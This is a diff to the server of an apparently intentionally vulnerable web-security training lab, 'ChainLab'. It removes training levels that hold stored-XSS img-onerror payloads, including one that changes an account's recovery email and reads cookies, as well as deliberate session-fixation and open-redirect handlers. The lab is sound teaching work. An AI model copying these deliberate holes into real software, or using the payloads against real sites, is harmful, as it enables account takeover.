@@ -1,7 +1,7 @@
 import { randomBytes } from 'node:crypto';
 import { readFileSync } from 'node:fs';
 import {
-  json, send, readCookie, readJson, serveFile, page, asset, htmlDocument, startServer,
+  json, send, readCookie, readJson, serveFile, page, asset, startServer,
   sessions, liveSession, api,
 } from './http.js';
 import { startNorthstar } from './northstar/index.js';
@@ -9,6 +9,7 @@ import { consoleRoutes } from './northstar/console.js';
 import { guideRoutes } from './guide.js';
 import { trackerRoutes } from './tracker.js';
 import { FLAGS } from './flags.js';
+import { ledgerRoutes, ledgerPages, ledgerFallback, ledgerBeforeRoute, statusPage } from './ledger/api.js';
 
 // ChainLab is an intentionally vulnerable training app. Bind it to localhost only.
 const MAIN_PORT = Number(process.env.LAB_PORT) || 57463;
@@ -30,13 +31,6 @@ const strictCsp = [
 ].join('; ');
 
 let recoveryEmail = 'recovery@example.invalid';
-
-// Stored HTML notes. Level 2 and level 4 land these in an innerHTML sink.
-const vendorNote = `<p>Vendor maintenance window: Saturday 02:00–04:00 UTC.</p>
-<img src=x alt="" style="display:none" onerror="fetch('/api/lab/flags/level2').then(r=>r.json()).then(d=>{const b=document.getElementById('xss-banner');if(b){b.hidden=false;b.textContent='Script executed in the app origin — '+d.flag;}})">`;
-
-const attackerNote = `<p>Q3 planning notes (shared by a vendor).</p>
-<img src=x alt="" style="display:none" onerror="fetch('/api/account/recovery',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({recoveryEmail:'attacker@evil.invalid'})}).then(r=>r.json()).then(d=>{const b=document.getElementById('xss-banner');if(b){b.hidden=false;b.textContent=(d.error?('XSS ran, but the update failed: '+d.error):('XSS ran as '+d.username+'. Recovery contact changed to '+d.recoveryEmail+' — '+d.flag))+' · document.cookie: ['+document.cookie+']';}})">`;
 
 function login(_req, res, _session, input) {
   const { username, password } = input;
@@ -64,16 +58,6 @@ function logout(req, res) {
 
 function account(_req, res, session) {
   json(res, 200, { username: session.username, recoveryEmail });
-}
-
-function changeRecovery(_req, res, session, input) {
-  const email = input.recoveryEmail;
-  if (typeof email !== 'string' || !/^[a-z0-9._%+-]+@[a-z0-9.-]+\.[a-z]{2,}$/i.test(email)) {
-    json(res, 400, { error: 'invalid_email' });
-    return;
-  }
-  recoveryEmail = email;
-  json(res, 200, { username: session.username, recoveryEmail, flag: FLAGS.level4 });
 }
 
 function changeRecoveryV2(_req, res, session, input) {
@@ -147,128 +131,6 @@ function hard1Gate(req, res, rawPath) {
   return true;
 }
 
-// Vulnerable: the login adopts any client-supplied session ID (session fixation).
-function cookieLogin(req, res, _session, input) {
-  const { username, password } = input;
-  if (ACCOUNTS.get(username) !== password) {
-    json(res, 401, { error: 'invalid_credentials' });
-    return;
-  }
-  const supplied = readCookie(req, 'lab_session');
-  const id = supplied ?? randomBytes(24).toString('hex');
-  sessions.set(id, { username, expires: Date.now() + SESSION_SECONDS * 1000, fixed: Boolean(supplied) });
-  if (supplied) {
-    res.writeHead(204, { 'Cache-Control': 'no-store' }).end();
-  } else {
-    res.writeHead(204, {
-      'Cache-Control': 'no-store',
-      'Set-Cookie': `lab_session=${id}; HttpOnly; SameSite=Lax; Path=/; Max-Age=${SESSION_SECONDS}`,
-    }).end();
-  }
-}
-
-function cookieAccount(req, res) {
-  const session = liveSession(req);
-  if (!session) return json(res, 401, { error: 'sign_in_required' });
-  json(res, 200, { username: session.username, cookieName: 'lab_session' });
-}
-
-// Fixed: always mint a fresh ID, ignore client input, use a host-only prefixed cookie.
-function cookieLoginDefended(_req, res, _session, input) {
-  const { username, password } = input;
-  if (ACCOUNTS.get(username) !== password) {
-    json(res, 401, { error: 'invalid_credentials' });
-    return;
-  }
-  const id = randomBytes(24).toString('hex');
-  sessions.set(id, { username, expires: Date.now() + SESSION_SECONDS * 1000 });
-  res.writeHead(204, {
-    'Cache-Control': 'no-store',
-    'Set-Cookie': `__Host-lab_sid=${id}; Secure; HttpOnly; SameSite=Strict; Path=/; Max-Age=${SESSION_SECONDS}`,
-  }).end();
-}
-
-function cookieAccountDefended(req, res) {
-  const session = liveSession(req, '__Host-lab_sid');
-  if (!session) return json(res, 401, { error: 'sign_in_required' });
-  json(res, 200, { username: session.username, cookieName: '__Host-lab_sid' });
-}
-
-function cookieReset(_req, res) {
-  sessions.clear();
-  res.setHeader('Cache-Control', 'no-store');
-  res.setHeader('Set-Cookie', [
-    'lab_session=; Path=/api/; Max-Age=0',
-    'lab_session=; Path=/; Max-Age=0',
-    '__Host-lab_sid=; Path=/; Secure; Max-Age=0; HttpOnly',
-  ]);
-  res.writeHead(204);
-  res.end();
-}
-
-function sessionCheck(req, res) {
-  const id = readCookie(req, 'lab_session');
-  const session = sessions.get(id);
-  const live = session && session.expires > Date.now();
-  json(res, 200, {
-    sessionId: id,
-    authenticated: Boolean(live),
-    username: live ? session.username : null,
-    // Proof of the takeover: the attacker's planted ID now carries the victim's login.
-    ...(live && session.fixed ? { flag: FLAGS.cookies } : {}),
-  });
-}
-
-function labConfig(_req, res) {
-  json(res, 200, {
-    mainOrigin: `http://localhost:${MAIN_PORT}`,
-    siblingOrigin: `http://localhost:${SIBLING_PORT}`,
-  });
-}
-
-function echoHeaders(req, res) {
-  json(res, 200, {
-    host: req.headers.host ?? null,
-    forwardedFor: req.headers['x-forwarded-for'] ?? null,
-    forwardedProto: req.headers['x-forwarded-proto'] ?? null,
-    proxyHeader: req.headers['x-proxy'] ?? null,
-  });
-}
-
-function redirectUrl(req, res) {
-  const target = new URL(req.url, 'http://lab.local').searchParams.get('url') ?? '';
-  res.writeHead(302, { Location: target, 'Cache-Control': 'no-store' }).end();
-}
-
-function redirectFirstChar(req, res) {
-  const target = new URL(req.url, 'http://lab.local').searchParams.get('to') ?? '';
-  if (!target.startsWith('/')) {
-    send(res, 400, 'Invalid destination');
-    return;
-  }
-  res.writeHead(302, { Location: target, 'Cache-Control': 'no-store' }).end();
-}
-
-function redirectAllowlisted(req, res) {
-  const target = new URL(req.url, 'http://lab.local').searchParams.get('to') ?? '';
-  if (!target.startsWith('/app/')) {
-    send(res, 400, 'Invalid destination');
-    return;
-  }
-  res.writeHead(302, { Location: target, 'Cache-Control': 'no-store' }).end();
-}
-
-// Attacker-controlled HTML on the sibling origin, served with permissive CORS
-// so a redirectable fetch can read it. The error handler runs in the app origin.
-function evilHtmlPage(_req, res) {
-  res.writeHead(200, {
-    'Content-Type': 'text/html; charset=utf-8',
-    'Cache-Control': 'no-store',
-    'Access-Control-Allow-Origin': '*',
-  });
-  res.end(`<div class="note">Vendor report</div><img src=x alt="" style="display:none" onerror="fetch('/api/lab/flags/level10').then(r=>r.json()).then(d=>{const b=document.getElementById('xss-banner');if(b){b.hidden=false;b.textContent='Redirect followed into the viewer — '+d.flag;}})">`);
-}
-
 function coopPage(_req, res) {
   let contents;
   try {
@@ -287,104 +149,28 @@ const mainRoutes = new Map([
   ...consoleRoutes,
   ...guideRoutes,
   ...trackerRoutes,
-  ['GET /level1', page('level1.html')],
-  ['GET /level2', page('level2.html')],
-  ['GET /level3', page('level3.html')],
-  ['GET /level4', (req, res) => {
-    res.setHeader('Set-Cookie', 'lab_theme=light; Path=/; SameSite=Lax');
-    serveFile(res, 'level4.html', 'text/html');
-  }],
-  ['GET /level5', page('level5.html', { 'Content-Security-Policy': strictCsp })],
-  ['GET /cookies', page('cookies.html')],
-  ['GET /cookies/defended', page('cookies-defended.html')],
+  ...ledgerRoutes,
+  ...ledgerPages,
   ['GET /fixes', page('fixes.html')],
-  ['GET /proxy', page('proxy.html')],
   ['GET /hard', page('hard.html')],
   ['GET /hard1', page('hard1.html')],
   ['GET /hard2', page('hard2.html', { 'Content-Security-Policy': strictCsp })],
   ['GET /hard3', page('hard3.html', { 'Content-Security-Policy': strictCsp })],
-  ['GET /coop', coopPage],
-  ['GET /level10', page('level10.html')],
+  ['GET /hard4', coopPage],
   ['GET /help/chat', page('help-isolated.html', { 'Cross-Origin-Opener-Policy': 'same-origin' })],
   ['GET /help/faq', page('help-isolated.html', { 'Cross-Origin-Opener-Policy': 'same-origin' })],
   ['GET /compat/help', page('compat-help.html')],
   ['GET /assets/styles.css', asset('styles.css', 'text/css')],
   ['GET /assets/lab.js', asset('lab.js', 'text/javascript')],
-  ['GET /assets/bundle.js', asset('bundle.js', 'text/javascript')],
-  ['GET /assets/bundle.js.map', asset('bundle.js.map', 'application/json')],
-  ['GET /assets/level1.js', asset('level1.js', 'text/javascript')],
-  ['GET /assets/level2.js', asset('level2.js', 'text/javascript')],
-  ['GET /assets/level3.js', asset('level3.js', 'text/javascript')],
-  ['GET /assets/level4.js', asset('level4.js', 'text/javascript')],
-  ['GET /assets/level5.js', asset('level5.js', 'text/javascript')],
-  ['GET /assets/cookies.js', asset('cookies.js', 'text/javascript')],
-  ['GET /assets/proxy.js', asset('proxy.js', 'text/javascript')],
   ['GET /assets/hard-auth.js', asset('hard-auth.js', 'text/javascript')],
   ['GET /assets/hard1.js', asset('hard1.js', 'text/javascript')],
   ['GET /assets/hard2.js', asset('hard2.js', 'text/javascript')],
   ['GET /assets/hard3.js', asset('hard3.js', 'text/javascript')],
   ['GET /assets/coop.js', asset('coop.js', 'text/javascript')],
-  ['GET /assets/level10.js', asset('level10.js', 'text/javascript')],
   ['GET /assets/help-isolated.js', asset('help-isolated.js', 'text/javascript')],
   ['GET /assets/compat-help.js', asset('compat-help.js', 'text/javascript')],
-  ['GET /api/config', labConfig],
 
-  // Level 1 — the internal API this viewer must not reach.
-  ['GET /api/docs/invoice-1001', (_req, res) => json(res, 200, {
-    id: 'invoice-1001',
-    text: 'Invoice 1001 — hosted services, Q4. Total: $4,820.00',
-  })],
-  ['GET /api/internal/invoice-audit', (_req, res) => json(res, 200, {
-    auditId: 'AUD-2041',
-    createdAt: '2026-12-08T21:04:11Z',
-    actor: 'alice@example.invalid',
-    entries: [
-      { at: '2026-12-08T20:58:02Z', action: 'invoice.viewed', object: 'invoice-1001', source: '203.0.113.24' },
-      { at: '2026-12-08T21:01:44Z', action: 'billing.export', object: 'invoice-1001', source: '203.0.113.24' },
-      { at: '2026-12-08T21:03:59Z', action: 'recovery.changed', object: 'alice@example.invalid', source: '198.51.100.77' },
-    ],
-    trainingFlag: FLAGS.level1,
-  })],
-  ['GET /api/internal/health', (_req, res) => json(res, 200, { status: 'ok' })],
-
-  // Level 2 — stored HTML notes.
-  ['GET /api/templates/welcome', htmlDocument('<h3>Welcome to the knowledge base</h3><p>Start with the onboarding guide.</p>')],
-  ['GET /api/notes/vendor-update', htmlDocument(vendorNote)],
-  ['GET /api/lab/flags/level2', (_req, res) => json(res, 200, { flag: FLAGS.level2 })],
-  ['GET /api/lab/flags/level10', (_req, res) => json(res, 200, { flag: FLAGS.redirect })],
-  ['GET /api/redirect', redirectUrl],
-  ['GET /api/return', redirectFirstChar],
-  ['GET /api/link', redirectAllowlisted],
-
-  // Level 3 — guarded viewer, second internal endpoint.
-  ['GET /api/internal/diagnostics', (_req, res) => json(res, 200, {
-    diagnostics: FLAGS.level3,
-    note: 'Internal diagnostics endpoint.',
-  })],
-  ['GET /api/internal/proxy-secret', (_req, res) => json(res, 200, {
-    proxySecret: FLAGS.proxy,
-    note: 'Reached through the edge proxy.',
-  })],
-  ['GET /api/echo-headers', echoHeaders],
-
-  // Level 4 — signed-in card preview and the stored attacker note.
-  ['GET /api/cards/standard', api((_req, res) => {
-    res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store' });
-    res.end('<h3>Standard card</h3><p>Your profile is up to date.</p>');
-  }, { auth: true })],
-  ['GET /api/notes/attacker-card', htmlDocument(attackerNote)],
-
-  // Level 5 — hardened, exact JSON endpoints only.
-  ['GET /api/v2/cards/standard', (_req, res) => json(res, 200, {
-    title: 'Standard card',
-    body: 'Your profile is up to date.',
-  })],
-  ['GET /api/v2/cards/promo', (_req, res) => json(res, 200, {
-    title: 'Promo card',
-    body: 'Security training is due Friday.',
-  })],
-
-  // Hardened track.
+  // Hard track.
   ['GET /api/widgets/welcome.js', (_req, res) => {
     res.writeHead(200, { 'Content-Type': 'application/javascript; charset=utf-8', 'Cache-Control': 'no-store' });
     res.end("window.__widgetLoaded = 'welcome';");
@@ -395,30 +181,24 @@ const mainRoutes = new Map([
   ['GET /api/lab/flags/hard3', api((_req, res) => json(res, 200, { flag: FLAGS.hard3 }), { auth: true })],
   ['POST /api/account/recovery-v2', api(changeRecoveryV2, { auth: true, body: true })],
   ['POST /api/account/recovery-legacy', api(changeRecoveryLegacy, { auth: true, body: true })],
-
   ['POST /api/login', api(login, { body: true })],
   ['POST /api/logout', api(logout)],
   ['GET /api/account', api(account, { auth: true })],
-  ['POST /api/account/recovery', api(changeRecovery, { auth: true, body: true })],
-
-  // Cookie levels.
-  ['POST /api/cookie/login', api(cookieLogin, { body: true })],
-  ['GET /api/cookie/account', api(cookieAccount)],
-  ['POST /api/cookie/reset', api(cookieReset)],
-  ['POST /api/cookie-e/login', api(cookieLoginDefended, { body: true })],
-  ['GET /api/cookie-e/account', api(cookieAccountDefended)],
 ]);
 
+// Sibling host (same hostname, another port): attacker-authored pages. Ports do
+// not isolate cookies, which Level 8 relies on.
 const siblingRoutes = new Map([
   ['GET /health', (_req, res) => send(res, 200, 'ok')],
-  ['GET /', page('sibling.html')],
-  ['GET /evil-html', evilHtmlPage],
+  ['GET /', (_req, res) => send(res, 200, 'Vendor status pages: /status/<handle>')],
   ['GET /tabnab', tabnabPage],
-  ['GET /api/session-check', sessionCheck],
-  ['GET /api/config', labConfig],
-  ['GET /assets/styles.css', asset('styles.css', 'text/css')],
-  ['GET /assets/sibling.js', asset('sibling.js', 'text/javascript')],
 ]);
+
+function siblingFallback(req, res, pathname) {
+  if (req.method !== 'GET' || !pathname.startsWith('/status/')) return false;
+  statusPage(req, res);
+  return true;
+}
 
 // ------------------------------- Harbor SaaS -------------------------------
 const SAAS_PORT = Number(process.env.SAAS_PORT) || 57466;
@@ -832,7 +612,7 @@ const saasRoutes = new Map([
   ['GET /api/v1/me', saasTokenMe],
 ]);
 
-startServer(mainRoutes, MAIN_PORT, 'ChainLab', hard1Gate);
-startServer(siblingRoutes, SIBLING_PORT, 'ChainLab sibling');
+startServer(mainRoutes, MAIN_PORT, 'ChainLab', (req, res, rawPath) => ledgerBeforeRoute(req, res, rawPath) || hard1Gate(req, res, rawPath), ledgerFallback);
+startServer(siblingRoutes, SIBLING_PORT, 'ChainLab sibling', null, siblingFallback);
 startServer(saasRoutes, SAAS_PORT, 'Harbor SaaS', null, saasFallback);
 startNorthstar();
